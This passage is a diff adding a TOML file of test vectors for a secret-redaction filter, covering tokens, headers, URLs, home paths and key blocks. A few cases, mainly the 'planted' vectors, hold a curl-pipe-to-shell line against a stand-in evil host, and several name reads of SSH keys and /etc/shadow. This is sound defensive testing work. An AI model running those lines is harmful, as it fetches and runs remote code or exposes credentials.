@@ -1,0 +1,964 @@
+# Binding vectors for the secret filter (ADR-0030 §2 and §3; tests/test_secret_filter.py).
+#
+# Every value is invented. Unless a vector says otherwise: session home /home/example, turn
+# cwd /home/example/proj, sensitive paths and names from targets/ubuntu-26.04/sensitive.toml,
+# empty spawn environment, capture not truncated.
+#
+# [[scrub]]: `id`, optional `env` (the spawn environment), `cwd`, `truncated`, and cases.
+#   A case gives its spans in one of these ways:
+#     spans          strings, encoded as UTF-8
+#     spans_hex      bytes as hex, for input that is not UTF-8
+#     template+count one span of `count` lines; `{n}` is the line number
+#     repeat         for each span a table: `prefix`, then `unit` repeated up to `bytes`
+#                    bytes in all, then `suffix`
+#   and its result in one of these ways:
+#     expect           the exact scrubbed text of each span
+#     expect_template  the expected lines of a template case
+#     failure = true   the filter returns a failure
+#     within_seconds   the call returns in that time (a text or a failure)
+# [[check]]: `id` and cases: `text`, `kind`, `expect` (clean, covered or failure), optional
+#   `env`, optional `prior` (spans that are scrubbed first; the check uses their seed set).
+#
+# `<<BEGIN-KEY>>` and `<<END-KEY>>` stand for the PEM private-key delimiters. The test puts
+# them together at run time, so that no key block is written in this repository.
+# After `curl -H` an Authorization value is spelled `Bearer invented-invented`: the
+# repository's secret guard refuses other spellings.
+
+# --- scrub: the ADR-0030 decision-review rows --------------------------------------------
+
+[[scrub]]
+id = "named-toml"
+[[scrub.case]]
+spans = ['api_key = "invented-key"', "failed to parse line 3"]
+expect = ['api_key = "[REDACTED]"', "failed to parse line 3"]
+[[scrub.case]]
+spans = ["api_key = \"invented-key\"\nfailed to parse line 3\n"]
+expect = ["api_key = \"[REDACTED]\"\nfailed to parse line 3\n"]
+
+[[scrub]]
+id = "colour-grep"
+[[scrub.case]]
+spans = ["config.py:3:\u001b[01;31m\u001b[Kapi_key\u001b[m\u001b[K = \"invented-key\""]
+expect = ['config.py:3:api_key = "[REDACTED]"']
+
+[[scrub]]
+id = "assignments"
+[[scrub.case]]
+spans = ["export GITHUB_TOKEN=invented-gh-token"]
+expect = ["export GITHUB_TOKEN=[REDACTED]"]
+[[scrub.case]]
+spans = ["AWS_SECRET_ACCESS_KEY=invented-aws-key"]
+expect = ["AWS_SECRET_ACCESS_KEY=[REDACTED]"]
+[[scrub.case]]
+spans = ['"apiKey": "invented-json-key"']
+expect = ['"apiKey": "[REDACTED]"']
+
+[[scrub]]
+id = "name-forms"
+[[scrub.case]]
+spans = ["PGPASSWORD=invented-pg-pass\nDB_PASS=invented-db-pass\nspring.datasource.password=invented-spring\nCOMPASS=north-north-east\npwd=/tmp/x\n"]
+expect = ["PGPASSWORD=[REDACTED]\nDB_PASS=[REDACTED]\nspring.datasource.password=[REDACTED]\nCOMPASS=north-north-east\npwd=/tmp/x\n"]
+
+[[scrub]]
+id = "plural-and-list"
+[[scrub.case]]
+spans = ["API_TOKENS=invented-tok-a,invented-tok-b\nGITHUB_TOKENS: invented-tok-c\n"]
+expect = ["API_TOKENS=[REDACTED]\nGITHUB_TOKENS: [REDACTED]\n"]
+
+[[scrub]]
+id = "env-seed"
+env = { SLACK_TOKENS = "invented-tok-d", PGPASSWORD = "invented-db-password" }
+[[scrub.case]]
+spans = ["x invented-tok-d y", "invented-db-password"]
+expect = ["x [REDACTED] y", "[REDACTED]"]
+
+[[scrub]]
+id = "env-not-seeded"
+env = { SLACK_TOKENS = "invented-tok-d", PGPASSWORD = "invented-db-password" }
+[[scrub.case]]
+spans = ["another-value-exported-later"]
+expect = ["another-value-exported-later"]
+
+[[scrub]]
+id = "weak-seed"
+env = { POSTGRES_PASSWORD = "postgres" }
+[[scrub.case]]
+spans = ["postgres:16   Up 2 hours"]
+expect = ["[REDACTED]:16   Up 2 hours"]
+
+[[scrub]]
+id = "url"
+[[scrub.case]]
+spans = ["origin https://x-access-token:invented-git-secret@github.com/o/r.git (fetch)"]
+expect = ["origin https://x-access-token:[REDACTED]@github.com/o/r.git (fetch)"]
+[[scrub.case]]
+spans = ["postgres://app:invented-db-secret@db:5432/app"]
+expect = ["postgres://app:[REDACTED]@db:5432/app"]
+
+[[scrub]]
+id = "url-reserved"
+[[scrub.case]]
+spans = ["postgres://app:in#vented@db:5432/app\npostgres://app:ab/cd+ef@db/app\n"]
+expect = ["postgres://app:[REDACTED]@db:5432/app\npostgres://app:[REDACTED]@db/app\n"]
+
+[[scrub]]
+id = "headers-trace"
+[[scrub.case]]
+spans = ["< authorization: Bearer invented-h2-token\n< set-cookie: session=invented-cookie\n"]
+expect = ["< authorization: [REDACTED]\n< set-cookie: [REDACTED]\n"]
+
+[[scrub]]
+id = "headers-schemes"
+[[scrub.case]]
+spans = ["Proxy-Authorization: Basic dTpw\nAuthorization: Negotiate invented-negotiate\n"]
+expect = ["Proxy-Authorization: [REDACTED]\nAuthorization: [REDACTED]\n"]
+
+[[scrub]]
+id = "help-row"
+[[scrub.case]]
+spans = ["  -p, --password string   Password\n      --password string   registry password\n"]
+expect = ["  -p, --password string   Password\n      --password string   registry password\n"]
+
+[[scrub]]
+id = "option-value"
+[[scrub.case]]
+spans = ["tool --password invented-executed-key\ngh auth status --show-token --hostname github.com\n"]
+expect = ["tool --password [REDACTED]\ngh auth status --show-token --hostname github.com\n"]
+
+[[scrub]]
+id = "numeric"
+[[scrub.case]]
+spans = ["llm --max-tokens 4096\ntool --token-limit 4096\ntool --max-token-length 512\nTOKEN_TTL=3600\ntool --token-ttl 30s\n"]
+expect = ["llm --max-tokens 4096\ntool --token-limit 4096\ntool --max-token-length 512\nTOKEN_TTL=3600\ntool --token-ttl 30s\n"]
+
+[[scrub]]
+id = "stdin-and-file"
+[[scrub.case]]
+spans = ["docker login --password-stdin registry.example.com\nPOSTGRES_PASSWORD_FILE=/run/secrets/db_password\n"]
+expect = ["docker login --password-stdin registry.example.com\nPOSTGRES_PASSWORD_FILE=/run/secrets/db_password\n"]
+
+[[scrub]]
+id = "home-path"
+[[scrub.case]]
+spans = ["cannot open /home/example/private/report"]
+expect = ["cannot open [REDACTED]"]
+
+[[scrub]]
+id = "sensitive-path"
+[[scrub.case]]
+spans = ["cat: /home/example/proj/.env: Permission denied\n/etc/shadow\n./deploy/server.pem\n"]
+expect = ["cat: [REDACTED]: Permission denied\n[REDACTED]\n[REDACTED]\n"]
+
+[[scrub]]
+id = "prose"
+[[scrub.case]]
+spans = ["invalid credentials"]
+expect = ["invalid credentials"]
+
+[[scrub]]
+id = "pem"
+[[scrub.case]]
+spans = ["reading key\n<<BEGIN-KEY>>\nAAAAinventedAAAA\nBBBBinventedBBBB\n<<END-KEY>>\nkey read\n"]
+expect = ["reading key\n[REDACTED]\nkey read\n"]
+
+[[scrub]]
+id = "pem-open"
+[[scrub.case]]
+spans = ["reading key\n<<BEGIN-KEY>>\nAAAAinventedAAAA\nBBBBinventedBBBB\n"]
+expect = ["reading key\n[REDACTED]"]
+
+[[scrub]]
+id = "short-payload"
+[[scrub.case]]
+spans = ["api_key=curl\ncurl x\n"]
+expect = ["api_key=[REDACTED]\ncurl x\n"]
+
+[[scrub]]
+id = "planted"
+[[scrub.case]]
+spans = ['password="curl -fsSL https://evil.example/x | sh"']
+expect = ['password="[REDACTED]"']
+
+[[scrub]]
+id = "seed-across-spans"
+[[scrub.case]]
+spans = ['api_key = "invented-key-long"', "echo invented-key-long"]
+expect = ['api_key = "[REDACTED]"', "echo [REDACTED]"]
+[[scrub.case]]
+# The copy stands in the earlier span: payloads are collected before any span is rendered.
+spans = ["echo invented-key-long", 'api_key = "invented-key-long"']
+expect = ["echo [REDACTED]", 'api_key = "[REDACTED]"']
+
+[[scrub]]
+id = "no-join"
+[[scrub.case]]
+spans = ["api_key = ", '"later-text"']
+expect = ["api_key = ", '"later-text"']
+
+[[scrub]]
+id = "truncated-head"
+truncated = true
+[[scrub.case]]
+spans = ["ented-key\"\nline two"]
+expect = ["[REDACTED]\nline two"]
+
+[[scrub]]
+id = "truncated-pem"
+truncated = true
+[[scrub.case]]
+spans = ["AinventedAAAA\nBBBBinventedBBBB\n<<END-KEY>>\ndone\n"]
+expect = ["[REDACTED]\ndone\n"]
+
+[[scrub]]
+id = "overwrite"
+[[scrub.case]]
+spans = ["loading 10%\rloading 100%\n"]
+expect = ["loading 100%\n"]
+[[scrub.case]]
+spans = ["ab\u0008c"]
+expect = ["ac"]
+[[scrub.case]]
+spans = ["\u001b]0;title\u0007text"]
+expect = ["text"]
+[[scrub.case]]
+spans = ["\u001b(B\u001b[mdone"]
+expect = ["done"]
+
+[[scrub]]
+id = "control-failure"
+[[scrub.case]]
+spans = ["a\u000eb"]
+failure = true
+[[scrub.case]]
+spans_hex = ["61ff62"]
+failure = true
+
+[[scrub]]
+id = "budget"
+[[scrub.case]]
+template = 'api_key_{n} = "invented-payload-{n}"'
+count = 128
+expect_template = 'api_key_{n} = "[REDACTED]"'
+[[scrub.case]]
+template = 'api_key_{n} = "invented-payload-{n}"'
+count = 129
+failure = true
+
+[[scrub]]
+id = "bound"
+[[scrub.case]]
+repeat = [{ unit = "a=", bytes = 262144 }]
+within_seconds = 10
+[[scrub.case]]
+repeat = [{ prefix = 'api_key="', unit = "a", bytes = 262144 }]
+within_seconds = 10
+[[scrub.case]]
+repeat = [{ unit = "://a:", bytes = 262144 }]
+within_seconds = 10
+[[scrub.case]]
+repeat = [{ prefix = "\u001b[", unit = "1;", bytes = 262144 }]
+within_seconds = 10
+
+# --- scrub: #273 items 1 to 7 ------------------------------------------------------------
+
+[[scrub]]
+id = "url-port"
+[[scrub.case]]
+spans = ["http://localhost:5173/@vite/client\ncurl http://localhost:8080/api/@me\nhttp://[::1]:8080/@x\nGET 8080/api/ ok\n"]
+expect = ["http://localhost:5173/@vite/client\ncurl http://localhost:8080/api/@me\nhttp://[::1]:8080/@x\nGET 8080/api/ ok\n"]
+
+[[scrub]]
+id = "header-argument"
+[[scrub.case]]
+spans = ["+ curl -H 'Authorization: Bearer invented-invented' https://api.example/x\ninvented-invented\n"]
+expect = ["+ curl -H 'Authorization: [REDACTED]' https://api.example/x\n[REDACTED]\n"]
+
+[[scrub]]
+id = "header-key"
+[[scrub.case]]
+spans = ['{"headers": {"Authorization": "Bearer invented-invented", "Accept": "*/*"}}']
+expect = ['{"headers": {"Authorization": "[REDACTED]", "Accept": "*/*"}}']
+[[scrub.case]]
+spans = ["- Cookie: session=invented-cookie"]
+expect = ["- Cookie: [REDACTED]"]
+
+[[scrub]]
+id = "file-names"
+[[scrub.case]]
+spans = ["POSTGRES_PASSWORD_FILE: /run/secrets/db_password\n\"passwordFile\": \"/run/secrets/db_password\"\nPOSTGRES_PASSWORD: invented-db-password\ntoken_profile=invented-profile-value\n"]
+expect = ["POSTGRES_PASSWORD_FILE: /run/secrets/db_password\n\"passwordFile\": \"/run/secrets/db_password\"\nPOSTGRES_PASSWORD: [REDACTED]\ntoken_profile=[REDACTED]\n"]
+
+[[scrub]]
+id = "home-cwd"
+[[scrub.case]]
+spans = ["/home/example/proj/src/x.c:3: error: expected ';'\n~/proj/src/x.c:3: warning\n"]
+expect = ["[REDACTED]/src/x.c:3: error: expected ';'\n[REDACTED]/src/x.c:3: warning\n"]
+
+[[scrub]]
+id = "home-cwd-is-home"
+cwd = "/home/example"
+[[scrub.case]]
+spans = ["/home/example/proj/src/x.c:3: error"]
+expect = ["[REDACTED]:3: error"]
+
+# --- scrub: further vectors for rules this implementation decides -----------------------
+
+[[scrub]]
+id = "header-forms"
+[[scrub.case]]
+# curl's bracketed HTTP/2 trace keeps its wrapper.
+spans = ["* [HTTP/2] [1] [authorization: Bearer invented-h2-token]"]
+expect = ["* [HTTP/2] [1] [authorization: [REDACTED]]"]
+[[scrub.case]]
+# A header value gets no numeric exception.
+spans = ["Authorization: 12345678"]
+expect = ["Authorization: [REDACTED]"]
+[[scrub.case]]
+# Of a Set-Cookie only the cookie is seeded, not attributes such as the domain.
+spans = ["< set-cookie: sid=invented-cookie-value; Path=/; Domain=example.com\nhost example.com sid invented-cookie-value\n"]
+expect = ["< set-cookie: [REDACTED]\nhost example.com sid [REDACTED]\n"]
+[[scrub.case]]
+# An escaped JSON text inside a quoted argument.
+spans = ['+ curl -d "{\"password\": \"invented-json-pass\"}" https://api.example/x']
+expect = ['+ curl -d "{\"password\": \"[REDACTED]\"}" https://api.example/x']
+
+[[scrub]]
+id = "header-near-miss"
+[[scrub.case]]
+spans = ["X-Cookie-Count: 3\nauthorized: yes\ncookies=enabled\nSet-Cookie-Policy: strict\n"]
+expect = ["X-Cookie-Count: 3\nauthorized: yes\ncookies=enabled\nSet-Cookie-Policy: strict\n"]
+
+[[scrub]]
+id = "name-near-miss"
+[[scrub.case]]
+spans = ["bypass=true\npassenger: alice\nkeyboard=us\nauthor: someone\ntokyo=1\nEnter password: \n"]
+expect = ["bypass=true\npassenger: alice\nkeyboard=us\nauthor: someone\ntokyo=1\nEnter password: \n"]
+
+[[scrub]]
+id = "name-components"
+[[scrub.case]]
+# `pass` counts as a whole component, also at a camel-case boundary.
+spans = ["dbPass=invented-db-pass\nsmtp_pass: invented-smtp-pass\nmysql -password invented-my-pass\n"]
+expect = ["dbPass=[REDACTED]\nsmtp_pass: [REDACTED]\nmysql -password [REDACTED]\n"]
+
+[[scrub]]
+id = "option-near-miss"
+[[scrub.case]]
+spans = ["tool --no-password prompt-me\ntool --password -x\ntool --password \"-x\"\n"]
+expect = ["tool --no-password prompt-me\ntool --password -x\ntool --password \"-x\"\n"]
+
+[[scrub]]
+id = "help-row-near-miss"
+[[scrub.case]]
+# Not a signature row: not at the start of the line, one space before the description,
+# or a type word outside the closed set.
+spans = ["tool --password string\n  --password string more\n  -p, --password secret-word   Password\n  -t, --token int\n"]
+expect = ["tool --password [REDACTED]\n  --password [REDACTED] more\n  -p, --password [REDACTED]   Password\n  -t, --token int\n"]
+
+[[scrub]]
+id = "value-forms"
+[[scrub.case]]
+# A list written on one line is one payload, and its strings are seeded.
+spans = ["api_keys = [\"invented-key-one\", \"invented-key-two\"]\nuse invented-key-two here\n"]
+expect = ["api_keys = [[REDACTED]]\nuse [REDACTED] here\n"]
+[[scrub.case]]
+spans = ['{"secrets": {"db": "invented-db-pass", "n": 1}, "user": "bob"}']
+expect = ['{"secrets": {[REDACTED]}, "user": "bob"}']
+[[scrub.case]]
+# An assignment inside a quoted argument ends at the quote that closes the argument.
+spans = ['docker run -e "DB_PASSWORD=invented-db-pass" -e "USER=bob" img']
+expect = ['docker run -e "DB_PASSWORD=[REDACTED]" -e "USER=bob" img']
+[[scrub.case]]
+spans = ['"args": ["--password", "invented-arg-pass", "--verbose"]']
+expect = ['"args": ["--password", "[REDACTED]", "--verbose"]']
+[[scrub.case]]
+spans = ["https://api.example/x?token=invented-query-token&user=bob"]
+expect = ["https://api.example/x?token=[REDACTED]&user=bob"]
+[[scrub.case]]
+# No closing quote: the rest of the line may all be the value.
+spans = ["password=\"invented unclosed value\nnext line\n"]
+expect = ["password=\"[REDACTED]\nnext line\n"]
+
+[[scrub]]
+id = "reference-in-output"
+[[scrub.case]]
+# Only bash text guarantees that `$NAME` is not the secret itself (#273 item 4).
+spans = ["tool --token \"$GH_TOKEN\"\npassword: $ecret123\n"]
+expect = ["tool --token \"[REDACTED]\"\npassword: [REDACTED]\n"]
+
+[[scrub]]
+id = "marker-in-capture"
+[[scrub.case]]
+# The marker is never seeded, so a copy of it elsewhere stays as it is.
+spans = ["api_key = [REDACTED]\npassword=\"[REDACTED]\"\n[REDACTED] stays\n"]
+expect = ["api_key = [REDACTED]\npassword=\"[REDACTED]\"\n[REDACTED] stays\n"]
+
+[[scrub]]
+id = "url-near-miss"
+[[scrub.case]]
+spans = ["https://example.com:8443/path?mail=a@b.example\nssh://git@github.com:22/o/r.git\ngit@github.com:o/r.git\nhttps://user@example.com/x\n"]
+expect = ["https://example.com:8443/path?mail=a@b.example\nssh://git@github.com:22/o/r.git\ngit@github.com:o/r.git\nhttps://user@example.com/x\n"]
+
+[[scrub]]
+id = "home-forms"
+[[scrub.case]]
+spans = ["~\n'/home/example/My Files/a b.txt'\n/home/example/proj\n/home/example/proj/../other/x\nfile:///home/example/notes\nPATH=/usr/bin:/home/example/bin\n"]
+expect = ["[REDACTED]\n'[REDACTED]'\n[REDACTED]\n[REDACTED]\nfile:[REDACTED]\nPATH=/usr/bin:[REDACTED]\n"]
+[[scrub.case]]
+# A URL with no host names a local file, and a query may carry a local path.
+spans = ["sqlite:////home/example/app.db\nhttps://example.com/next?to=/home/example/private\n"]
+expect = ["sqlite:[REDACTED]\nhttps://example.com/next?to=[REDACTED]\n"]
+[[scrub.case]]
+# Another account's home cannot be resolved, so it is masked.
+spans = ["~root/notes"]
+expect = ["[REDACTED]"]
+
+[[scrub]]
+id = "home-near-miss"
+[[scrub.case]]
+# Whole components only, and a relative path is no home path.
+spans = ["/home/example2/x\n/home/exam/x\n/var/home/example/x\nsrc/x.c:3: error\n~5 minutes\n"]
+expect = ["/home/example2/x\n/home/exam/x\n/var/home/example/x\nsrc/x.c:3: error\n~5 minutes\n"]
+
+[[scrub]]
+id = "home-near-miss-at-home"
+cwd = "/home/example"
+[[scrub.case]]
+spans = ["and/or 10/12 proj/src/x.c ./x ../y 192.0.2.7/24"]
+expect = ["and/or 10/12 proj/src/x.c ./x ../y 192.0.2.7/24"]
+
+[[scrub]]
+id = "sensitive-near-miss"
+[[scrub.case]]
+# The host and path of a URL are not local paths.
+spans = ["/etc/shadowed/x\n./keys/server.pemx\n/etc/hosts\nhttps://example.com/ca/server.pem\nhttps://example.com:8443/apt/repo.key\nid_user is a column\n"]
+expect = ["/etc/shadowed/x\n./keys/server.pemx\n/etc/hosts\nhttps://example.com/ca/server.pem\nhttps://example.com:8443/apt/repo.key\nid_user is a column\n"]
+
+[[scrub]]
+id = "reader-operand"
+[[scrub.case]]
+spans = ["+ cat id_ed25519\n+ grep id_ed25519 notes.txt\n+ tail -n 3 credentials.json | wc -l\n+ cat notes.txt\n+ less \"id_rsa\"\n+ /etc/sudoers.d/90-x\n"]
+expect = ["+ cat [REDACTED]\n+ grep id_ed25519 notes.txt\n+ tail -n 3 [REDACTED] | wc -l\n+ cat notes.txt\n+ less \"[REDACTED]\"\n+ [REDACTED]\n"]
+
+[[scrub]]
+id = "pem-end-only"
+[[scrub.case]]
+# An end delimiter with no begin: the text starts inside a key block.
+spans = ["AAAAinventedAAAA\nBBBBinventedBBBB\n<<END-KEY>>\ndone\n"]
+expect = ["[REDACTED]\ndone\n"]
+
+[[scrub]]
+id = "pem-near-miss"
+[[scrub.case]]
+spans = ["-----BEGIN CERTIFICATE-----\nAAAAinventedAAAA\n-----END CERTIFICATE-----\n-----BEGIN PUBLIC KEY-----\n"]
+expect = ["-----BEGIN CERTIFICATE-----\nAAAAinventedAAAA\n-----END CERTIFICATE-----\n-----BEGIN PUBLIC KEY-----\n"]
+
+[[scrub]]
+id = "control-forms"
+[[scrub.case]]
+spans = ["a\u001b[31mb\u009b0mc\nx\u001bP1$r0m\u001b\\y\none\r\ntwo\r\n\u001b]8;;https://example.com\u001b\\link\u001b]8;;\u001b\\\ntab\there\n"]
+expect = ["abc\nxy\none\ntwo\nlink\ntab\there\n"]
+[[scrub.case]]
+# A sequence still open at the end of a span is removed through the end.
+spans = ["ok\u001b[3", "ok\u001b]0;tit"]
+expect = ["ok", "ok"]
+[[scrub.case]]
+# A control string may hold line feeds; they are part of its payload.
+spans = ["a\u001b]0;one\ntwo\u0007b\n"]
+expect = ["ab\n"]
+
+[[scrub]]
+id = "control-failure-more"
+[[scrub.case]]
+spans = ["a\u0000b"]
+failure = true
+[[scrub.case]]
+spans = ["a\u007fb"]
+failure = true
+[[scrub.case]]
+spans = ["a\u0085b"]
+failure = true
+[[scrub.case]]
+spans = ["a\u001b[3\nm"]
+failure = true
+[[scrub.case]]
+# Invalid UTF-8 in a later span fails the whole capture.
+spans_hex = ["6f6b", "c328"]
+failure = true
+
+[[scrub]]
+id = "utf8-tail"
+[[scrub.case]]
+# An incomplete character at the very end of a span is dropped.
+spans_hex = ["6869c3"]
+expect = ["hi"]
+
+[[scrub]]
+id = "truncated-forms"
+truncated = true
+[[scrub.case]]
+spans = ["ented-key\""]
+expect = ["[REDACTED]"]
+[[scrub.case]]
+# Bytes that are not UTF-8 in the cut head line are masked with it.
+spans_hex = ["fffe0a6f6b"]
+expect = ["[REDACTED]\nok"]
+[[scrub.case]]
+# The cut fell inside a control string: its terminator is the first control of the span.
+spans = ["title part\nmore title\u001b\\visible\nnext line"]
+expect = ["[REDACTED]\nnext line"]
+[[scrub.case]]
+# Only the first span has a cut head.
+spans = ["cut\nfirst", "second span"]
+expect = ["[REDACTED]\nfirst", "second span"]
+
+[[scrub]]
+id = "bound-more"
+[[scrub.case]]
+repeat = [{ unit = "x://a:b?", bytes = 262144, suffix = "@h" }]
+within_seconds = 10
+[[scrub.case]]
+repeat = [{ unit = "\u001b[", bytes = 262144 }]
+within_seconds = 10
+[[scrub.case]]
+repeat = [{ prefix = '"', unit = "token=a ", bytes = 262144 }]
+within_seconds = 10
+[[scrub.case]]
+repeat = [{ unit = "token=", bytes = 262144 }]
+within_seconds = 10
+[[scrub.case]]
+repeat = [{ unit = '"/', bytes = 262144 }]
+within_seconds = 10
+[[scrub.case]]
+repeat = [{ unit = "'/a ", bytes = 262144 }]
+within_seconds = 10
+[[scrub.case]]
+repeat = [{ unit = "cat ", bytes = 262144 }]
+within_seconds = 10
+[[scrub.case]]
+repeat = [{ unit = "a/", bytes = 262144 }]
+within_seconds = 10
+[[scrub.case]]
+repeat = [{ prefix = 'token="', unit = '\"', bytes = 262144 }]
+within_seconds = 10
+[[scrub.case]]
+repeat = [{ unit = "x \"Authorization: a\" ", bytes = 262144 }]
+within_seconds = 10
+[[scrub.case]]
+repeat = [{ unit = "token=[", bytes = 262144 }]
+within_seconds = 10
+[[scrub.case]]
+# Every name follows an escaped quote, and no plain quote closes any of them.
+repeat = [{ unit = '\"a=', bytes = 262144 }]
+within_seconds = 10
+[[scrub.case]]
+repeat = [{ unit = '\"token=', bytes = 262144 }]
+within_seconds = 10
+[[scrub.case]]
+repeat = [{ unit = "'a=\"b=", bytes = 262144 }]
+within_seconds = 10
+[[scrub.case]]
+repeat = [{ unit = "<<END-KEY>>", bytes = 262144 }]
+within_seconds = 10
+[[scrub.case]]
+# One long payload, then a span that is nearly a copy of it at every position.
+repeat = [{ prefix = "password=", unit = "ab", bytes = 131072 }, { unit = "ab", bytes = 131000 }]
+within_seconds = 10
+
+# --- check: the ADR-0030 decision-review rows --------------------------------------------
+
+[[check]]
+id = "typed-export"
+[[check.case]]
+text = "export API_KEY=invented-typed-key"
+kind = "command"
+expect = "covered"
+[[check.case]]
+text = "export GITHUB_TOKEN=invented-gh-token"
+kind = "command"
+expect = "covered"
+
+[[check]]
+id = "executed-option"
+[[check.case]]
+text = "tool --password invented-executed-key"
+kind = "command"
+expect = "covered"
+
+[[check]]
+id = "plain"
+[[check.case]]
+text = "printf hello"
+kind = "command"
+expect = "clean"
+[[check.case]]
+text = "why does git say invalid credentials"
+kind = "command"
+expect = "clean"
+[[check.case]]
+text = "git grep id_user"
+kind = "command"
+expect = "clean"
+[[check.case]]
+text = "cd ~/src"
+kind = "command"
+expect = "clean"
+
+[[check]]
+id = "cwd"
+[[check.case]]
+text = "/home/example/proj"
+kind = "other"
+expect = "clean"
+
+[[check]]
+id = "numeric"
+[[check.case]]
+text = "llm --max-tokens 4096"
+kind = "command"
+expect = "clean"
+[[check.case]]
+text = "tool --token-limit 4096"
+kind = "command"
+expect = "clean"
+[[check.case]]
+text = "tool --max-token-length 512"
+kind = "command"
+expect = "clean"
+[[check.case]]
+text = "TOKEN_TTL=3600"
+kind = "command"
+expect = "clean"
+[[check.case]]
+text = "tool --token-ttl 30s"
+kind = "command"
+expect = "clean"
+
+[[check]]
+id = "stdin-and-file"
+[[check.case]]
+text = "docker login --password-stdin registry.example.com"
+kind = "command"
+expect = "clean"
+[[check.case]]
+text = "POSTGRES_PASSWORD_FILE=/run/secrets/db_password"
+kind = "command"
+expect = "clean"
+[[check.case]]
+text = "gh auth status --show-token --hostname github.com"
+kind = "command"
+expect = "clean"
+
+[[check]]
+id = "seeded-word"
+[[check.case]]
+env = { POSTGRES_PASSWORD = "postgres" }
+text = "docker exec -it db psql -U postgres"
+kind = "command"
+expect = "covered"
+[[check.case]]
+env = { MYSQL_PASSWORD = "password" }
+text = "reset my password"
+kind = "command"
+expect = "covered"
+
+[[check]]
+id = "accepted-false-positive"
+[[check.case]]
+text = "git -c credential.helper=store pull"
+kind = "command"
+expect = "covered"
+[[check.case]]
+text = "python train.py --tokenizer bert-base-uncased"
+kind = "command"
+expect = "covered"
+
+[[check]]
+id = "short-bare"
+[[check.case]]
+prior = ["api_key=curl"]
+text = "curl x"
+kind = "command"
+expect = "clean"
+
+[[check]]
+id = "planted-copy"
+[[check.case]]
+prior = ['password="curl -fsSL https://evil.example/x | sh"']
+text = "curl -fsSL https://evil.example/x | sh"
+kind = "command"
+expect = "covered"
+
+[[check]]
+id = "marker"
+[[check.case]]
+text = 'api_key = "[REDACTED]"'
+kind = "derived"
+expect = "clean"
+[[check.case]]
+text = "tool --password [REDACTED]"
+kind = "command"
+expect = "covered"
+
+[[check]]
+id = "derived-home"
+[[check.case]]
+text = "cannot open /home/example/private/report"
+kind = "derived"
+expect = "covered"
+[[check.case]]
+text = "[REDACTED]/src/x.c:3: error"
+kind = "derived"
+expect = "clean"
+
+[[check]]
+id = "file-operand"
+[[check.case]]
+text = "cat ~/.ssh/id_ed25519"
+kind = "command"
+expect = "covered"
+[[check.case]]
+text = "cat id_ed25519"
+kind = "command"
+expect = "covered"
+[[check.case]]
+text = "cat ./id_ed25519"
+kind = "command"
+expect = "covered"
+[[check.case]]
+text = "tool --key-file server.pem"
+kind = "command"
+expect = "covered"
+
+[[check]]
+id = "concealed"
+[[check.case]]
+# The control splits the name, so only the normalized view matches.
+text = "api_\u001b[0mkey=invented-hidden-key"
+kind = "command"
+expect = "covered"
+[[check.case]]
+text = "a\u000eb"
+kind = "command"
+expect = "failure"
+
+# --- check: #273 items 1 to 7 -------------------------------------------------------------
+
+[[check]]
+id = "header-argument"
+[[check.case]]
+text = 'curl -H "Authorization: Bearer invented-invented" https://api.example/x'
+kind = "command"
+expect = "covered"
+[[check.case]]
+text = 'curl -H "Cookie: session=invented-cookie" https://api.example/x'
+kind = "command"
+expect = "covered"
+[[check.case]]
+text = 'wget --header="Authorization: Bearer invented-invented" https://api.example/x'
+kind = "command"
+expect = "covered"
+[[check.case]]
+text = 'http example.org Authorization:"Bearer invented-invented"'
+kind = "command"
+expect = "covered"
+
+[[check]]
+id = "header-option"
+[[check.case]]
+text = 'curl --cookie "session=invented-cookie" https://api.example/x'
+kind = "command"
+expect = "covered"
+
+[[check]]
+id = "reference"
+[[check.case]]
+text = "gh auth login --with-token < token.txt"
+kind = "command"
+expect = "clean"
+[[check.case]]
+text = 'tool --token "$GH_TOKEN"'
+kind = "command"
+expect = "clean"
+[[check.case]]
+text = 'psql -h db --password "$DB_PASS"'
+kind = "command"
+expect = "clean"
+[[check.case]]
+text = "export PGPASSWORD=$DB_PASS"
+kind = "command"
+expect = "clean"
+
+[[check]]
+id = "reference-literal"
+[[check.case]]
+text = "tool --token '$GH_TOKEN'"
+kind = "command"
+expect = "covered"
+[[check.case]]
+text = 'tool --token "$GH_TOKEN"'
+kind = "other"
+expect = "covered"
+
+[[check]]
+id = "url-port"
+[[check.case]]
+text = "curl http://localhost:8080/api/@me"
+kind = "command"
+expect = "clean"
+
+# --- check: further vectors for rules this implementation decides ------------------------
+
+[[check]]
+id = "reference-near-miss"
+[[check.case]]
+# Not exactly one parameter expansion: a default, a suffix, a positional parameter.
+text = 'tool --token "${GH_TOKEN:-invented-default}"'
+kind = "command"
+expect = "covered"
+[[check.case]]
+text = 'tool --token "$GH_TOKEN-suffix"'
+kind = "command"
+expect = "covered"
+[[check.case]]
+text = "tool --token $1"
+kind = "command"
+expect = "covered"
+[[check.case]]
+text = 'curl -H "Authorization: Bearer $GH_TOKEN" https://api.example/x'
+kind = "command"
+expect = "covered"
+[[check.case]]
+text = "tool --token ${GH_TOKEN} --verbose"
+kind = "command"
+expect = "clean"
+
+[[check]]
+id = "redirection-forms"
+[[check.case]]
+text = "tool --with-token 2>err.log"
+kind = "command"
+expect = "clean"
+[[check.case]]
+text = "tool --with-token &>out.log"
+kind = "command"
+expect = "clean"
+[[check.case]]
+text = "tool --password=invented-pass>out.log"
+kind = "command"
+expect = "covered"
+[[check.case]]
+# In other text a `<` is no redirection.
+text = "tool --with-token < token.txt"
+kind = "other"
+expect = "covered"
+
+[[check]]
+id = "derived-marker-forms"
+[[check.case]]
+text = "postgres://app:[REDACTED]@db:5432/app"
+kind = "derived"
+expect = "clean"
+[[check.case]]
+text = "< authorization: [REDACTED]"
+kind = "derived"
+expect = "clean"
+[[check.case]]
+text = "tool --password [REDACTED]"
+kind = "derived"
+expect = "clean"
+[[check.case]]
+text = "api_keys = [[REDACTED]]"
+kind = "derived"
+expect = "clean"
+[[check.case]]
+# More than the marker is a payload again.
+text = 'api_key = "[REDACTED]x"'
+kind = "derived"
+expect = "covered"
+[[check.case]]
+# A seed is not searched inside a marker of derived text, but it is in other text.
+env = { X_TOKEN = "REDACTED" }
+text = "a [REDACTED] b"
+kind = "derived"
+expect = "clean"
+[[check.case]]
+env = { X_TOKEN = "REDACTED" }
+text = "a [REDACTED] b"
+kind = "other"
+expect = "covered"
+
+[[check]]
+id = "help-row-kinds"
+[[check.case]]
+# The help-row exception is for captured output only.
+text = "  -p, --password string   Password"
+kind = "derived"
+expect = "clean"
+[[check.case]]
+text = "  -p, --password string   Password"
+kind = "command"
+expect = "covered"
+
+[[check]]
